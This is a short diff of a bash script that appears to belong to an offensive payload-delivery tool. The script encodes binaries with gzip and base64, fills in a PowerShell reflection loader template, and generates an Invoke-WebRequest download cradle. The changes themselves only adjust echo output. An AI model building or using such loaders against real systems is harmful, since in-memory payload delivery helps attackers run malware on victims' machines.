@@ -37,7 +37,8 @@ run_windows_reflection_powershell() {
     payload_file=$(escape_sed "$payload_file")
     sed -E -i "s/\{payload_file\}/$payload_file/g" "$target_ps_file"
     sed -E -i "s/\{payload_args\}/$payload_args/g" "$target_ps_file"
-    generate_iwr_cradle "$target_ps_file"
+    output_cmd=$(generate_iwr_cradle "$target_ps_file")
+    echo "$output_cmd"
 
 }
 
@@ -50,7 +51,7 @@ encode_binary() {
     local payload_output_ext=${binary_file##*.}
     encoded_payload_output=${binary_file%.$payload_output_ext}.txt
     gzip -c "$binary_file" | base64 -w0 > "$encoded_payload_output"
-    echo "$encoded_payload_output"
+    echo "encoded payload: $encoded_payload_output"
 }
 
 create_powershell_assembly() {
@@ -67,6 +68,7 @@ create_powershell_assembly() {
     fi
     local payload_file="$encoded_payload_output"
     binary_name=$(basename "$payload_file")
+    echo "Creating PowerShell assembly for $binary_name"
     local target_ps_file="run_assembly_$binary_name.ps1"
     echo "Creating PowerShell assembly for $encoded_payload_output"
     payload_file=$(escape_sed "$payload_file")
